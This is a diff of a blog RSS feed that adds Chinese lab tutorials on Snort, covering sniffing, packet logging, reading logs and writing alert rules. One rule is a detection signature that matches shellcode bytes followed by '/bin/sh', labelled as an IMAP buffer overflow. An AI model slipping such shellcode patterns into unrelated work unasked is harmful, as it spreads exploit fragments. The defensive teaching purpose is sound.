+<li>
+<p>嗅探器模式是Snort工作的基本模式。只要运行Snort时不加载规则，它就可以从网络上读取数据包并连续不断地显示在屏幕上，直到用户按下Ctrl+C键终止。这时，Snort将显示统计信息。Snort使用Libpcap网络驱动库。在这种模式下，Snort将网卡设置为混在模式，读取并解析共享信道中的网络数据包。</p>
+<p>在嗅探模式下，Snort也可以将这些信息记录到日志文件中。这些文件随后可以用Snort或者tcpdump查看。这种模式的用户并非很大，因为现在有很多可以记录包的工具了。在这种模式下并不需要snort.conf配置文件。</p>
+<p>命令snort-？可以查看相关参数信息，这里只介绍基本的嗅探器模式命令参数：</p>
+<p>-i：设置网络接口。</p>
+<p>-v：把TCP/IP包头信息打印在屏幕上，使用这个命令将使snort只输出IP和TCP/UDP/ICMP的包头信息；</p>
+<p>-d：显示包的应用层数据；</p>
+<p>-e：显示数据链路层的信息；</p>
+<p>这些选项开关还可以分开写或者任意结合在一起。例如：snort-d-v-e这条命令就和命令snort-vde等价。</p>
+<p>数据包记录器模式把数据包记录到硬盘上，通过对文件的读取或者解析数据包发现需要的信息。数据表记录器模式将数据包记录在日志文件中，通过查看日志文件可获取信息。</p>
+<p>数据包记录器相关命令参数介绍：</p>
+<p>-l：设置数据包文件存放目录，默认目录是/var/log/snort。</p>
+<p>-r：从pcap格式的文件中读取数据包(读取tcpdump格式的文件)</p>
+</li>
+</ul>
+</li>
+<li>
+<p>理解数据包的结构。</p>
+</li>
+</ul>
+<h3 id="任务2配置数据包嗅探">任务2：配置数据包嗅探</h3><ul>
+<li>
+<p>登录虚拟机后，输入命令snort-v，进行snort的启动。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-fc78b372df02.webp">
+        <img src="/images/ids/ids-fc78b372df02.webp"
+             alt="基于 CentOS 7 的 Snort 入侵检测系统配置与实验：任务2：配置数据包嗅探 配图 57"
+             
+             loading="lazy" decoding="async" width="573" height="148"/>
+    </a>
+</div>
+</p>
+<p>启动snort会得到回显。红框部分为当前运行的模式。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-580193ff48ee.webp">
+        <img src="/images/ids/ids-580193ff48ee.webp"
+             alt="基于 CentOS 7 的 Snort 入侵检测系统配置与实验：任务2：配置数据包嗅探 配图 58"
+             
+             loading="lazy" decoding="async" width="1131" height="543"/>
+    </a>
+</div>
+</p>
+<p>初始化输出插件部分。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-6c2313d36489.webp">
+        <img src="/images/ids/ids-6c2313d36489.webp"
+             alt="基于 CentOS 7 的 Snort 入侵检测系统配置与实验：任务2：配置数据包嗅探 配图 59"
+             
+             loading="lazy" decoding="async" width="1131" height="543"/>
+    </a>
+</div>
+</p>
+<p>snort版本及版权信息。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-da7192da67ab.webp">
+        <img src="/images/ids/ids-da7192da67ab.webp"
+             alt="基于 CentOS 7 的 Snort 入侵检测系统配置与实验：任务2：配置数据包嗅探 配图 60"
+             
+             loading="lazy" decoding="async" width="1131" height="543"/>
+    </a>
+</div>
+</p>
+<p>数据包控制台的部分，查看格式内容后，然后输入Ctrl+C终止snort程序。</p>
+<p>切换到centos7的主机，因为centos终端显示的内容较少，且snort获取的内容还没又保存到日志中，所以使用桌面程序的终端进行后面的操作，输入startx启动桌面，然后在桌面上打开终端并输入命令snort-ieth0-vde命令，对eth0网卡进行监测。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-1cff5aa726eb.webp">
+        <img src="/images/ids/ids-1cff5aa726eb.webp"
+             alt="基于 CentOS 7 的 Snort 入侵检测系统配置与实验：任务2：配置数据包嗅探 配图 61"
+             
+             loading="lazy" decoding="async" width="1420" height="664"/>
+    </a>
+</div>
+</p>
+<p>然后切换到windows7客户机，点击开始输入cmd打开命令行终端，执行命令ping192.168.12.133-t。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-a6daf5166ef2.webp">
+        <img src="/images/ids/ids-a6daf5166ef2.webp"
+             alt="基于 CentOS 7 的 Snort 入侵检测系统配置与实验：任务2：配置数据包嗅探 配图 62"
+             
+             loading="lazy" decoding="async" width="946" height="472"/>
+    </a>
+</div>
+</p>
+<p>切换回centos7机器，Ctrl+C结束snort监测。查看完整数据包并进行分析，获取的数据包内容可能会有不同，以实际环境为准。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-4918838507fc.webp">
+        <img src="/images/ids/ids-4918838507fc.webp"
+             alt="基于 CentOS 7 的 Snort 入侵检测系统配置与实验：任务2：配置数据包嗅探 配图 63"
+             
+             loading="lazy" decoding="async" width="1440" height="861"/>
+    </a>
+</div>
+</p>
+<p>数据包中包含的信息有包捕获的时间。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-fecd73b9e22f.webp">
+        <img src="/images/ids/ids-fecd73b9e22f.webp"
+             alt="基于 CentOS 7 的 Snort 入侵检测系统配置与实验：任务2：配置数据包嗅探 配图 64"
+             
+             loading="lazy" decoding="async" width="1440" height="620"/>
+    </a>
+</div>
+</p>
+<p>数据包中可以得知源MAC地址及目的MAC地址。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-378ff363fe17.webp">
+        <img src="/images/ids/ids-378ff363fe17.webp"
+             alt="基于 CentOS 7 的 Snort 入侵检测系统配置与实验：任务2：配置数据包嗅探 配图 65"
+             
+             loading="lazy" decoding="async" width="1440" height="620"/>
+    </a>
+</div>
+</p>
+<p>可得知数据帧所负载的上层协议类型为IP（0x800），总长度为（0x4A）。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-300ebd99b337.webp">
+        <img src="/images/ids/ids-300ebd99b337.webp"
+             alt="基于 CentOS 7 的 Snort 入侵检测系统配置与实验：任务2：配置数据包嗅探 配图 66"
+             
+             loading="lazy" decoding="async" width="1440" height="620"/>
+    </a>
+</div>
+</p>
+<p>可以得知源IP地址为192.168.12.133，目的地址为192.168.12.142。（以实际IP为准）</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-463a999285a7.webp">
+        <img src="/images/ids/ids-463a999285a7.webp"
+             alt="基于 CentOS 7 的 Snort 入侵检测系统配置与实验：任务2：配置数据包嗅探 配图 67"
+             
+             loading="lazy" decoding="async" width="1440" height="620"/>
+    </a>
+</div>
+</p>
+<p>数据包中IP头的TTL值是64，TOS值为0。IP长度为20，IP载荷是60字节。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-6b8b017859ab.webp">
+        <img src="/images/ids/ids-6b8b017859ab.webp"
+             alt="基于 CentOS 7 的 Snort 入侵检测系统配置与实验：任务2：配置数据包嗅探 配图 68"
+             
+             loading="lazy" decoding="async" width="1440" height="620"/>
+    </a>
+</div>
+</p>
+<p>得知数据包的传输协议为ICMP。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-5b268527e182.webp">
+        <img src="/images/ids/ids-5b268527e182.webp"
+             alt="基于 CentOS 7 的 Snort 入侵检测系统配置与实验：任务2：配置数据包嗅探 配图 69"
+             
+             loading="lazy" decoding="async" width="1440" height="620"/>
+    </a>
+</div>
+</p>
+<p>输入命令cd/var/log/snort，ls查看当前目录下文件内容。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-bf5554fbe718.webp">
+        <img src="/images/ids/ids-bf5554fbe718.webp"
+             alt="基于 CentOS 7 的 Snort 入侵检测系统配置与实验：任务2：配置数据包嗅探 配图 70"
+             
+             loading="lazy" decoding="async" width="799" height="109"/>
+    </a>
+</div>
+</p>
+<p>在终端中执行命令snort-de-l/var/log/snort命令，该命令含义为启动snort，记录详细信息保存到路径为
+7/var/log/snort目录。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-5787b1658b19.webp">
+        <img src="/images/ids/ids-5787b1658b19.webp"
+             alt="基于 CentOS 7 的 Snort 入侵检测系统配置与实验：任务2：配置数据包嗅探 配图 71"
+             
+             loading="lazy" decoding="async" width="1440" height="874"/>
+    </a>
+</div>
+</p>
+<p>切换到地址为192.168.12.142的主机上，点击开始输入cmd打开命令行，在终端执行命令ping192.168.1.133-t。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-a6daf5166ef2.webp">
+        <img src="/images/ids/ids-a6daf5166ef2.webp"
+             alt="基于 CentOS 7 的 Snort 入侵检测系统配置与实验：任务2：配置数据包嗅探 配图 72"
+             
+             loading="lazy" decoding="async" width="946" height="472"/>
+    </a>
+</div>
+</p>
+<p>切换回地址为centos7的主机上，看到终端中显示warning信息。因为没有了-v参数，所以数据包信息不会在终端中显示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-7812c7e5d210.webp">
+        <img src="/images/ids/ids-7812c7e5d210.webp"
+             alt="基于 CentOS 7 的 Snort 入侵检测系统配置与实验：任务2：配置数据包嗅探 配图 73"
+             
+             loading="lazy" decoding="async" width="1440" height="745"/>
+    </a>
+</div>
+</p>
+<p>使用ctrl+c按键结束snort的进程。然后进入目录/var/log/snort，使用命令ls-l查看文件。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-150638f5d463.webp">
+        <img src="/images/ids/ids-150638f5d463.webp"
+             alt="基于 CentOS 7 的 Snort 入侵检测系统配置与实验：任务2：配置数据包嗅探 配图 74"
+             
+             loading="lazy" decoding="async" width="778" height="148"/>
+    </a>
+</div>
+</p>
+<p>8成功将snort的记录保存到文件中，而且这是二进制文件。因为系统本身记录的格式就是二进制的，如果再转换成我们能识别的ASCII格式无疑会加重系统负荷，所以Snort在做IDS使用时采用的是二进制格式记录，使用cat命令无法查看。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-4cb85d55ad68.webp">
+        <img src="/images/ids/ids-4cb85d55ad68.webp"
+             alt="基于 CentOS 7 的 Snort 入侵检测系统配置与实验：任务2：配置数据包嗅探 配图 75"
+             
+             loading="lazy" decoding="async" width="1440" height="605"/>
+    </a>
+</div>
+</p>
+<p>如果想查看所记录的日志就需要使用snort的-r参数。使用snort命令查看日志文件，执行命令snort-dvrsnort.log.1627106534，可以看到刚刚snort抓取的数据包信息，抓包信息可以会有差别，以实际环境为准。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-c90f28367659.webp">
+        <img src="/images/ids/ids-c90f28367659.webp"
+             alt="基于 CentOS 7 的 Snort 入侵检测系统配置与实验：任务2：配置数据包嗅探 配图 76"
+             
+             loading="lazy" decoding="async" width="1420" height="835"/>
+    </a>
+</div>
+</p>
+<p>使用此命令还可以提取部分感兴趣的数据，例如只读取ICMP包，输入命令snort-dvrsnort.log.1627106534icmp即可，会发现提取的内容全部是ICMP数据包。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-62588c520b1f.webp">
+        <img src="/images/ids/ids-62588c520b1f.webp"
+             alt="基于 CentOS 7 的 Snort 入侵检测系统配置与实验：任务2：配置数据包嗅探 配图 77"
+             
+             loading="lazy" decoding="async" width="1438" height="697"/>
+    </a>
+</div>
+</p>
+<p>只读取tcp包，输入命令snort-dvrsnort.log.1556524559tcp即可，因为本实验只进行了ping访问，只会有ICMP数据包，这里提取内容不会有数据包，可以将上面的ping操作改为访问192.168.12.133的80端口，然后再筛选tcp协议就会提取出tcp相关内容了。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-bc790b58f25a.webp">
+        <img src="/images/ids/ids-bc790b58f25a.webp"
+             alt="基于 CentOS 7 的 Snort 入侵检测系统配置与实验：任务2：配置数据包嗅探 配图 78"
+             
+             loading="lazy" decoding="async" width="1440" height="722"/>
+    </a>
+</div>
+</p>
+</li>
+</ul>
+<h2 id="三入侵行为检测与规则编写">三、入侵行为检测与规则编写</h2><h3 id="任务1学习入侵检测原理">任务1：学习入侵检测原理</h3><ul>
+<li>
+<p>进入centos7虚拟机后，输入startx命令打开桌面，然后打开一个终端，规则文件默认存放在/etc/snort/rules目录下，使用cd命令切换到目录下，ls命令进行查看。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-9549e7de89dc.webp">
+        <img src="/images/ids/ids-9549e7de89dc.webp"
+             alt="基于 CentOS 7 的 Snort 入侵检测系统配置与实验：任务1：学习入侵检测原理 配图 79"
+             
+             loading="lazy" decoding="async" width="1260" height="628"/>
+    </a>
+</div>
+</p>
+<p>一个规则文件中可以存放多条规则，每条规则由规则头和规则内容两部分组成。</p>
+<p>使用vim查看rules目录下的local.rules，添加一条对icmp数据包进行设置的规则。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-1879c38f6e04.webp">
+        <img src="/images/ids/ids-1879c38f6e04.webp"
+             alt="基于 CentOS 7 的 Snort 入侵检测系统配置与实验：任务1：学习入侵检测原理 配图 80"
+             
+             loading="lazy" decoding="async" width="1327" height="204"/>
+    </a>
+</div>
+</p>
+<p>alert icmp any any -&gt; any any (msg:&ldquo;icmp packet detected&rdquo;;sid:1000001;)，该命令中，alert为动作，icmp为协议，anyany为源地址及端口，–&gt;为方向，anyany为目的地址与端口。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-de150589824b.webp">
+        <img src="/images/ids/ids-de150589824b.webp"
+             alt="基于 CentOS 7 的 Snort 入侵检测系统配置与实验：任务1：学习入侵检测原理 配图 81"
+             
+             loading="lazy" decoding="async" width="943" height="151"/>
+    </a>
+</div>
+</p>
+<p>snort检测数据链路层包的头部来确定包的类型，如果协议类型是其他任何一种，snort检测IP头部来确定协议类型。协议部分仅仅在规则头部的条件中起作用。规则中的选项部分可以附加与协议无关的条件。</p>
+<p>比如添加一条新规则：</p>
+<p>alert icmp any any -&gt; any any (msg:&ldquo;ping with TTL:65&rdquo;;ttl:65;sid:1000002;)</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-790ea481696c.webp">
+        <img src="/images/ids/ids-790ea481696c.webp"
+             alt="基于 CentOS 7 的 Snort 入侵检测系统配置与实验：任务1：学习入侵检测原理 配图 82"
+             
+             loading="lazy" decoding="async" width="1405" height="205"/>
+    </a>
+</div>
+</p>
+<p>上面规则的含义是，ttl为规则体，匹配数据包中包含的ttl值，如果匹配则会发出报警信息msg。snort规则端口号段设置。</p>
+<p>编写规则对来自1024~2048端口的所有UDP包报警。</p>
+<p>alert udp any 1024:2048 -&gt; any any (msg:&ldquo;some udp ports&rdquo;;sid:1000003;)</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-cd1a15edd1a3.webp">
+        <img src="/images/ids/ids-cd1a15edd1a3.webp"
+             alt="基于 CentOS 7 的 Snort 入侵检测系统配置与实验：任务1：学习入侵检测原理 配图 83"
+             
+             loading="lazy" decoding="async" width="1411" height="288"/>
+    </a>
+</div>
+</p>
+<p>非运算符举例：“logudp！53–&gt;anyanylogudp”，该规则将记录除了53端口外的其他所有UDP通信。当想检测不包括本网络的数据包时，非运算符很有用，这也意味着信任自己所在网络的所有人。也可以在snort规则中指定一个地址列表，比如，网络中包含2个C类网络：192.168.1.0和192.168.2.0，要对除了这两个网络之外的其他地址应用规则，可以用以下的规则。</p>
+<p>alerticmp<div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-ac5bf75d842b.webp">
+        <img src="/images/ids/ids-ac5bf75d842b.webp"
+             alt="基于 CentOS 7 的 Snort 入侵检测系统配置与实验：任务1：学习入侵检测原理 配图 84"
+             
+             loading="lazy" decoding="async" width="1440" height="338"/>
+    </a>
+</div>
+</p>
+<p>snort规则中有两个地址段，其中一个是源地址，另一个是目的地址。在规则头中，源和目的之间的方向操作符十分重要，它指明哪一边的地址和端口是源，哪一边的是目的。可以用以下规则使到web服务器192.168.12.10/32的80端口的TTL为64的数据包触发报警。</p>
+<p>alerttcpanyany-&gt;192.168.12.10/3280(msg:&ldquo;TTL:64&rdquo;;ttl:64;sid:1000005;)</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-278431e863ec.webp">
+        <img src="/images/ids/ids-278431e863ec.webp"
+             alt="基于 CentOS 7 的 Snort 入侵检测系统配置与实验：任务1：学习入侵检测原理 配图 85"
+             
+             loading="lazy" decoding="async" width="1438" height="370"/>
+    </a>
+</div>
+</p>
+<p>编写规则检测来自C类网络192.168.86.0/24中的telnet服务器（端口23），并包含字符串kali的数据包。</p>
+<p>alerttcp192.168.86.0/2423-&gt;anyany(content:&ldquo;kali&rdquo;;msg:&ldquo;Detectedkali&rdquo;;sid:1000006;)</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-f1835d9ece1b.webp">
+        <img src="/images/ids/ids-f1835d9ece1b.webp"
+             alt="基于 CentOS 7 的 Snort 入侵检测系统配置与实验：任务1：学习入侵检测原理 配图 86"
+             
+             loading="lazy" decoding="async" width="1440" height="419"/>
+    </a>
+</div>
+</p>
+<p>同类规则也可以用于在该网络中检测来自或者去向任何telnet服务器的包，需要将方向段改为双向。</p>
+<p>alerttcp192.168.86.0/2423&lt;&gt;anyany(content:&ldquo;kali&rdquo;;msg:&ldquo;Detectedkali&rdquo;;sid:1000007;)</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-8876ed03a0e1.webp">
+        <img src="/images/ids/ids-8876ed03a0e1.webp"
+             alt="基于 CentOS 7 的 Snort 入侵检测系统配置与实验：任务1：学习入侵检测原理 配图 87"
+             
+             loading="lazy" decoding="async" width="1440" height="456"/>
+    </a>
+</div>
+</p>
+<p>snort规则体在规则头后面的一对圆括号里面，属于可选内容，作用是供检测引擎在规则头信息的基础上进一步的分析。规则体中包含多个选项，选项之间用“;”隔开。只有当选项里的条件都满足的时候，规则动作才会被执行。选项都是由关键词来定义的，一些选项中还会包含变量值。一个选项包含关键字和变量值两个主要部分，他们之间用“:”分隔。上面编写的规则中就定义了关键字为msg，字符串“kali”为变量。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-b20a5e7984bc.webp">
+        <img src="/images/ids/ids-b20a5e7984bc.webp"
+             alt="基于 CentOS 7 的 Snort 入侵检测系统配置与实验：任务1：学习入侵检测原理 配图 88"
+             
+             loading="lazy" decoding="async" width="1440" height="539"/>
+    </a>
+</div>
+</p>
+<p>snort中的content关键字介绍：</p>
+<p>content关键字是snort中比较重要的一个，它允许用户设置规则，在数据包载荷中搜索指定的内容并触发响应。进行content选项模式匹配时，调用BM模式匹配算法对包内容进行检查，检查时区分大小写。格式为“content:[!]”””;content关键字的选项数据比较复杂，可以包含混合的文本和二进制数据。二进制数据一般包含在管道符号（“|”）中，表示为十六进制字节码。alerttcpanyany-&gt;192.168.12.0/24143(content:&quot;|90C8C0FFFFFF|/bin/sh&quot;;msg:“IMAPbufferoverflow!”;sid:1000008;)</p>
+<p>根据上面的操作，在local.rules文件中已经添加了一些内容，下面在full报警模式下，ping访问记录警告。首先再次编辑local.rules文件，最终效果如下。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-ca3a54515aa7.webp">
+        <img src="/images/ids/ids-ca3a54515aa7.webp"
+             alt="基于 CentOS 7 的 Snort 入侵检测系统配置与实验：任务1：学习入侵检测原理 配图 89"
+             
+             loading="lazy" decoding="async" width="1440" height="546"/>
+    </a>
+</div>
+</p>
+<p>新打开一个终端执行命令cd/var/log/snort切换路径，ls查看路径并无任何文件。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-056188ace3b1.webp">
+        <img src="/images/ids/ids-056188ace3b1.webp"
+             alt="基于 CentOS 7 的 Snort 入侵检测系统配置与实验：任务1：学习入侵检测原理 配图 90"
+             
+             loading="lazy" decoding="async" width="838" height="111"/>
+    </a>
+</div>
+</p>
+<p>输入命令snort-c/etc/snort/snort.conf-Afull。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-e3ed0dc7b0ed.webp">
+        <img src="/images/ids/ids-e3ed0dc7b0ed.webp"
+             alt="基于 CentOS 7 的 Snort 入侵检测系统配置与实验：任务1：学习入侵检测原理 配图 91"
+             
+             loading="lazy" decoding="async" width="1440" height="788"/>
+    </a>
+</div>
+</p>
+<p>重新打开一个终端再次查看/var/log/snort文件夹下的内容，已经生成了alert文件和snort.log文件。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-bb66befd785a.webp">
+        <img src="/images/ids/ids-bb66befd785a.webp"
+             alt="基于 CentOS 7 的 Snort 入侵检测系统配置与实验：任务1：学习入侵检测原理 配图 92"
+             
+             loading="lazy" decoding="async" width="757" height="106"/>
+    </a>
+</div>
+</p>
+<p>alert文件中的内容就是在full报警模式下，配置规则进行验证所产生的警告记录。然后输入命令tail-f/var/log/snort/alert等待查看alert文件中的内容。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-892864a3fbd8.webp">
+        <img src="/images/ids/ids-892864a3fbd8.webp"
+             alt="基于 CentOS 7 的 Snort 入侵检测系统配置与实验：任务1：学习入侵检测原理 配图 93"
+             
+             loading="lazy" decoding="async" width="981" height="76"/>
+    </a>
+</div>
+</p>
+<p>切换到windows7虚拟机中，打开cmd命令窗口。执行普通命令ping192.168.12.133。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-995dcc47e365.webp">
+        <img src="/images/ids/ids-995dcc47e365.webp"
+             alt="基于 CentOS 7 的 Snort 入侵检测系统配置与实验：任务1：学习入侵检测原理 配图 94"
+             
+             loading="lazy" decoding="async" width="886" height="513"/>
+    </a>
+</div>
+</p>
+<p>切换回centos中，查看tail-f/var/log/snort/alert窗口并没有新数据产生。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-892864a3fbd8.webp">
+        <img src="/images/ids/ids-892864a3fbd8.webp"
+             alt="基于 CentOS 7 的 Snort 入侵检测系统配置与实验：任务1：学习入侵检测原理 配图 95"
+             
+             loading="lazy" decoding="async" width="981" height="76"/>
+    </a>
+</div>
+</p>
+<p>再次切换回windows机器中，输入ping-i65192.168.12.133。-i可以指定生存时间字段值。-i必须指定为65，要与在rules规则配置的ttl值相同。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-d154d229778a.webp">
+        <img src="/images/ids/ids-d154d229778a.webp"
+             alt="基于 CentOS 7 的 Snort 入侵检测系统配置与实验：任务1：学习入侵检测原理 配图 96"
+             
+             loading="lazy" decoding="async" width="874" height="397"/>
+    </a>
+</div>
+</p>
+<p>切换centos7虚拟机。再次查看tail-f/var/log/snort/alert的窗口，可以看到产生了报警数据，包含了sid（规则编号)，报警信息等，就是上面规则中的设置信息。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-eaa83859c7af.webp">
+        <img src="/images/ids/ids-eaa83859c7af.webp"
+             alt="基于 CentOS 7 的 Snort 入侵检测系统配置与实验：任务1：学习入侵检测原理 配图 97"
+             
+             loading="lazy" decoding="async" width="1102" height="658"/>
+    </a>
+</div>
+</p>
+</li>
+</ul>
+]]></content:encoded>
+    </item>
     <item>
       <title>网页篡改实验</title>
       <link>https://yuexuan521.github.io/zh/posts/%E7%BD%91%E9%A1%B5%E7%AF%A1%E6%94%B9%E5%AE%9E%E9%AA%8C/</link>
@@ -1579,6 +2651,433 @@
 ]]></content:encoded>
     </item>
     <item>
+      <title>嗅探与数据包记录器</title>
+      <link>https://yuexuan521.github.io/zh/posts/%E5%97%85%E6%8E%A2%E4%B8%8E%E6%95%B0%E6%8D%AE%E5%8C%85%E8%AE%B0%E5%BD%95%E5%99%A8/</link>
+      <pubDate>Fri, 27 Nov 2026 09:00:00 +0800</pubDate>
+      <guid>https://yuexuan521.github.io/zh/posts/%E5%97%85%E6%8E%A2%E4%B8%8E%E6%95%B0%E6%8D%AE%E5%8C%85%E8%AE%B0%E5%BD%95%E5%99%A8/</guid>
+      <description>使用 Snort 的嗅探模式与数据包记录器模式抓取、查看和保存网络流量，理解两种模式的区别。</description>
+      <content:encoded><![CDATA[<h2 id="实验目的">【实验目的】</h2><p>掌握snort嗅探模式和数据包记录器模式的使用方法。</p>
+<h2 id="知识点">【知识点】</h2><p>Snort嗅探，Snort数据包记录器。</p>
+<h2 id="实验原理">【实验原理】</h2><p>嗅探器模式是Snort工作的基本模式。只要运行Snort时不加载规则，它就可以从网络上读取数据包并连续不断地显示在屏幕上，直到用户按下Ctrl+C键终止。这时，Snort将显示统计信息。Snort使用Libpcap网络驱动库。在这种模式下，Snort将网卡设置为混在模式，读取并解析共享信道中的网络数据包。</p>
+<p>在嗅探模式下，Snort也可以将这些信息记录到日志文件中。这些文件随后可以用Snort或者tcpdump查看。这种模式的用户并非很大，因为现在有很多可以记录包的工具了。在这种模式下并不需要snort.conf配置文件。</p>
+<p>命令snort-？可以查看相关参数信息，这里只介绍基本的嗅探器模式命令参数：</p>
+<p>-i：设置网络接口。</p>
+<p>-v：把TCP/IP包头信息打印在屏幕上，使用这个命令将使snort只输出IP和TCP/UDP/ICMP的包头信息；</p>
+<p>-d：显示包的应用层数据；</p>
+<p>-e：显示数据链路层的信息；</p>
+<p>这些选项开关还可以分开写或者任意结合在一起。例如：snort-d-v-e这条命令就和命令snort-vde等价。</p>
+<p>数据包记录器模式把数据包记录到硬盘上，通过对文件的读取或者解析数据包发现需要的信息。数据表记录器模式将数据包记录在日志文件中，通过查看日志文件可获取信息。</p>
+<p>数据包记录器相关命令参数介绍：</p>
+<p>-l：设置数据包文件存放目录，默认目录是/var/log/snort。</p>
+<p>-r：从pcap格式的文件中读取数据包(读取tcpdump格式的文件)</p>
+<h2 id="软件工具">【软件工具】</h2><ul>
+<li>操作系统：Windows7、Centos7</li>
+<li>其他：Snort</li>
+</ul>
+<h2 id="实验拓扑">【实验拓扑】</h2><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-2937ab7b342b.webp">
+        <img src="/images/ids/ids-2937ab7b342b.webp"
+             alt="嗅探与数据包记录器：【实验拓扑】 配图 1"
+             
+             loading="eager" decoding="async" fetchpriority="high" width="628" height="211"/>
+    </a>
+</div>
+</p>
+<h2 id="实验目标">【实验目标】</h2><p>通过使用snort嗅探模式来对网卡系统进行监测，使用snort数据包记录器完成嗅探实验。</p>
+<h2 id="实验步骤">【实验步骤】</h2><p>登录虚拟机后，输入命令snort-v，进行snort的启动。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-fc78b372df02.webp">
+        <img src="/images/ids/ids-fc78b372df02.webp"
+             alt="嗅探与数据包记录器：【实验步骤】 配图 2"
+             
+             loading="lazy" decoding="async" width="573" height="148"/>
+    </a>
+</div>
+</p>
+<p>启动snort会得到回显。红框部分为当前运行的模式。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-580193ff48ee.webp">
+        <img src="/images/ids/ids-580193ff48ee.webp"
+             alt="嗅探与数据包记录器：【实验步骤】 配图 3"
+             
+             loading="lazy" decoding="async" width="1131" height="543"/>
+    </a>
+</div>
+</p>
+<p>初始化输出插件部分。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-6c2313d36489.webp">
+        <img src="/images/ids/ids-6c2313d36489.webp"
+             alt="嗅探与数据包记录器：【实验步骤】 配图 4"
+             
+             loading="lazy" decoding="async" width="1131" height="543"/>
+    </a>
+</div>
+</p>
+<p>snort版本及版权信息。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-da7192da67ab.webp">
+        <img src="/images/ids/ids-da7192da67ab.webp"
+             alt="嗅探与数据包记录器：【实验步骤】 配图 5"
+             
+             loading="lazy" decoding="async" width="1131" height="543"/>
+    </a>
+</div>
+</p>
+<p>数据包控制台的部分，查看格式内容后，然后输入Ctrl+C终止snort程序。</p>
+<p>切换到centos7的主机，因为centos终端显示的内容较少，且snort获取的内容还没又保存到日志中，所以使用桌面程序的终端进行后面的操作，输入startx启动桌面，然后在桌面上打开终端并输入命令snort-ieth0-vde命令，对eth0网卡进行监测。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-1cff5aa726eb.webp">
+        <img src="/images/ids/ids-1cff5aa726eb.webp"
+             alt="嗅探与数据包记录器：【实验步骤】 配图 6"
+             
+             loading="lazy" decoding="async" width="1420" height="664"/>
+    </a>
+</div>
+</p>
+<p>然后切换到windows7客户机，点击开始输入cmd打开命令行终端，执行命令ping192.168.12.133-t。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-a6daf5166ef2.webp">
+        <img src="/images/ids/ids-a6daf5166ef2.webp"
+             alt="嗅探与数据包记录器：【实验步骤】 配图 7"
+             
+             loading="lazy" decoding="async" width="946" height="472"/>
+    </a>
+</div>
+</p>
+<p>切换回centos7机器，Ctrl+C结束snort监测。查看完整数据包并进行分析，获取的数据包内容可能会有不同，以实际环境为准。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-4918838507fc.webp">
+        <img src="/images/ids/ids-4918838507fc.webp"
+             alt="嗅探与数据包记录器：【实验步骤】 配图 8"
+             
+             loading="lazy" decoding="async" width="1440" height="861"/>
+    </a>
+</div>
+</p>
